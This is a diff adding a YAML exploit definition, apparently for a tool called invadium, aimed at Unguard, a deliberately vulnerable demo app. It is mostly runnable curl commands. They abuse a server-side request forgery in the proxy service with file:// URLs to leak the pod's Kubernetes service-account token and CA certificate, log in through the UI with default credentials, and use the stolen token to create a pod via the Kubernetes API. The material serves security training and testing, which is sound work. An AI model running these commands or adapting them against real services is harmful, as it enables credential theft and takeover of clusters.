@@ -1,0 +1,157 @@
+id: unguard-ssrf
+name: Unguard SSRF
+desc: |
+  Spawns a pod based on a curl image and exploits the Server-Side Request
+  Forgery (SSRF) vulnerability in the Unguard proxy-service
+  (org.dynatrace.ssrfservice.ProxyController).
+
+  The proxy-service blindly fetches any user-controlled URL:
+    * GET /      -> Java HttpClient SSRF, needs the `url` and `header`
+                    params (http/https only)
+    * GET /image -> shells out to `curl` with an unsanitized `url` param and
+                    returns the response as a base64-encoded image. curl
+                    supports ANY protocol, including file://, so internal
+                  files can be leaked through the image URL.
+
+  The main exploit uses the /image endpoint to exfiltrate the proxy pod's
+  Kubernetes service-account JWT token from
+  /var/run/secrets/kubernetes.io/serviceaccount/token. That token belongs to
+  the unguard-proxy service account, which is allowed to create pods and
+  pods/exec - leaking it is a full cluster foothold, and the final step of
+  this exploit proves it by using the leaked token to spawn a pod in the
+  unguard namespace through the Kubernetes API.
+
+  The same SSRF can also be triggered through the Unguard UI by creating an
+  image post (POST /ui/api/post with an imageUrl), which makes the frontend
+  call the proxy-service /image endpoint with the attacker-controlled URL.
+
+  Every step prints clear [+] / [-] markers and the leaked or fetched data
+  to the invadium logs so the impact is directly visible.
+image: curlimages/curl
+env:
+  - name: PROXY_SERVICE_ADDRESS
+    value: http://unguard-proxy-service.unguard.svc.cluster.local
+    desc: Unguard proxy-service URL. Use the FQDN (<service>.<namespace>.svc.cluster.local) because the exploit pod runs in a different namespace, so the short name does not resolve
+  - name: TARGET
+    value: file:///var/run/secrets/kubernetes.io/serviceaccount/token
+    desc: URL the proxy-service fetches for us (file:// works on the /image curl endpoint; default leaks the pod's k8s service-account JWT token)
+  - name: FRONTEND_ADDRESS
+    value: http://unguard-frontend.unguard.svc.cluster.local
+    desc: Unguard frontend (UI) base URL (FQDN, see PROXY_SERVICE_ADDRESS)
+tags:
+  - ssrf
+  - unguard
+  - kubernetes
+links:
+  - https://github.com/dynatrace-oss/unguard
+  - https://owasp.org/www-community/attacks/Server_Side_Request_Forgery.md
+steps:
+  ssrf_curl_image:
+    name: Leak the service-account JWT via the curl image request
+    desc: |
+      Exploits GET /image (ProxyController.proxyUrlWithCurl): the
+      user-controlled URL is appended to a shell curl command, fetched and
+      returned base64-encoded as a fake jpg. With a file:// URL, curl reads
+      the proxy pod's local filesystem, so this step exfiltrates the
+      Kubernetes service-account JWT token (and namespace) of the
+      unguard-proxy pod - the SA may create pods and pods/exec, giving full
+      cluster access with the leaked token. The leaked data is printed to
+      the invadium logs.
+    commands:
+      - echo "[*] Non-blind SSRF via proxy GET /image - leaking files from the unguard-proxy pod with file:// URLs"
+      - echo "=== Leaked Kubernetes service-account JWT token ==="
+      - curl -sS --get "$PROXY_SERVICE_ADDRESS/image" --data-urlencode "url=$TARGET" | cut -d, -f2 | base64 -d
+      - echo ""
+      - echo "=== Leaked namespace of the unguard-proxy pod ==="
+      - curl -sS --get "$PROXY_SERVICE_ADDRESS/image" --data-urlencode "url=file:///var/run/secrets/kubernetes.io/serviceaccount/namespace" | cut -d, -f2 | base64 -d
+      - echo ""
+  ssrf_via_ui:
+    name: Leak the JWT via the Unguard UI
+    desc: |
+      Logs into the Unguard UI as the user $USERNAME (POST /ui/api/auth/login,
+      which sets the jwt session cookie), then creates an image post through
+      the UI API (POST /ui/api/post with an imageUrl), which makes the
+      frontend call the proxy-service /image endpoint with our file:// URL.
+      The created post is fetched back and its imageUrl (the base64-encoded
+      leaked file) is decoded and printed to the invadium logs.
+    commands:
+      - echo "[*] Logging into the Unguard UI as $USERNAME"
+      - >-
+        curl -sS -c /tmp/cookies.txt -X POST "$FRONTEND_ADDRESS/ui/api/auth/login" -H "Content-Type: application/json" -d "{\"username\": \"$USERNAME\", \"password\": \"$PASSWORD\"}"
+      - echo "[*] Creating an image post whose imageUrl points to $TARGET - the UI fetches it via the proxy-service"
+      - >-
+        postId=$(curl -sS -b /tmp/cookies.txt -X POST "$FRONTEND_ADDRESS/ui/api/post" -H "Content-Type: application/json" -d "{\"imageUrl\": \"$TARGET\"}" | tr -d "\"") && echo "[+] Post created with id: $postId"
+      - >-
+        echo "=== Content of the created post as stored in Unguard ==="
+      - >-
+        curl -sS -b /tmp/cookies.txt "$FRONTEND_ADDRESS/ui/api/post/$postId" | grep -o "\"imageUrl\": \"[^\"]*\"" | cut -d, -f2 | base64 -d
+      - echo ""
+    env:
+      - name: USERNAME
+        value: user
+        desc: Unguard username used to log into the UI
+      - name: PASSWORD
+        value: user
+        desc: Password for the Unguard user
+  spawn_pod:
+    name: Spawn a pod with the leaked service-account token
+    desc: |
+      Weaponizes the leaked token. Steps 1-2 fetch the unguard-proxy
+      service-account JWT token and the API server CA certificate through
+      the SSRF and store them locally (the exploit container persists
+      between steps). Step 3 builds a pod manifest, step 4 authenticates
+      against the Kubernetes API server as unguard-proxy and creates the
+      pod in the unguard namespace. Finally the step polls the API server
+      and logs a clear verdict on whether the pod was really started
+      (existence via HTTP status and pod phase).
+
+      This works because the namespaced Role granted to the unguard-proxy
+      service account allows create/list/get on pods and create on
+      pods/exec within the unguard release namespace. Note that on newer
+      clusters the projected token is short-lived (about 1 hour), so use it
+      quickly. Clean up with
+      `kubectl delete pod $POD_NAME -n $NAMESPACE` when done.
+    commands:
+      - echo "[*] Leaking the unguard-proxy service-account token and API server CA cert via the SSRF"
+      - >-
+        curl -sS --get "$PROXY_SERVICE_ADDRESS/image" --data-urlencode "url=$TARGET" | cut -d, -f2 | base64 -d > /tmp/sa-token
+      - >-
+        curl -sS --get "$PROXY_SERVICE_ADDRESS/image" --data-urlencode "url=file:///var/run/secrets/kubernetes.io/serviceaccount/ca.crt" | cut -d, -f2 | base64 -d > /tmp/ca.crt
+      - echo "[+] Leaked Kubernetes service-account JWT token (unguard-proxy):"
+      - cat /tmp/sa-token
+      - >-
+        printf "{\"apiVersion\":\"v1\",\"kind\":\"Pod\",\"metadata\":{\"name\":\"$POD_NAME\"},\"spec\":{\"containers\":[{\"name\":\"pwn\",\"image\":\"$POD_IMAGE\",\"command\":[\"sleep\",\"3600\"]}]}}" > /tmp/pod.json
+      - >-
+        echo "[*] Creating pod $POD_NAME in namespace $NAMESPACE via the Kubernetes API as the unguard-proxy service account"
+      - >-
+        curl -sS --cacert /tmp/ca.crt -H "Authorization: Bearer $(cat /tmp/sa-token)" -H "Content-Type: application/json" -X POST "$APISERVER/api/v1/namespaces/$NAMESPACE/pods" -d @/tmp/pod.json -w "\n[+] Pod creation request returned HTTP %{http_code}\n"
+      - |
+        echo "[*] Waiting for pod $POD_NAME to start ..."
+        status=000
+        for i in $(seq 1 20); do
+          status=$(curl -sS -o /dev/null -w "%{http_code}" --cacert /tmp/ca.crt -H "Authorization: Bearer $(cat /tmp/sa-token)" "$APISERVER/api/v1/namespaces/$NAMESPACE/pods/$POD_NAME")
+          if [ "$status" = "200" ]; then break; fi
+          sleep 2
+        done
+        if [ "$status" = "200" ]; then
+          echo "[+] Pod was really started: $POD_NAME exists in namespace $NAMESPACE (API server returned HTTP 200)"
+        else
+          echo "[-] Pod was NOT started - API server returned HTTP $status for pod $POD_NAME in namespace $NAMESPACE"
+        fi
+      - >-
+        echo "=== Current phase of pod $POD_NAME ==="
+      - >-
+        curl -sS --cacert /tmp/ca.crt -H "Authorization: Bearer $(cat /tmp/sa-token)" "$APISERVER/api/v1/namespaces/$NAMESPACE/pods/$POD_NAME" | grep -o "\"phase\": \"[A-Za-z]*\"" | head -1
+    env:
+      - name: APISERVER
+        value: https://kubernetes.default.svc
+        desc: Kubernetes API server address reachable from inside the cluster
+      - name: NAMESPACE
+        value: unguard
+        desc: Unguard release namespace where the leaked token may create pods
+      - name: POD_NAME
+        value: ssrf-pwned
+        desc: Name of the pod that gets created
+      - name: POD_IMAGE
+        value: busybox
+        desc: Container image used by the spawned pod
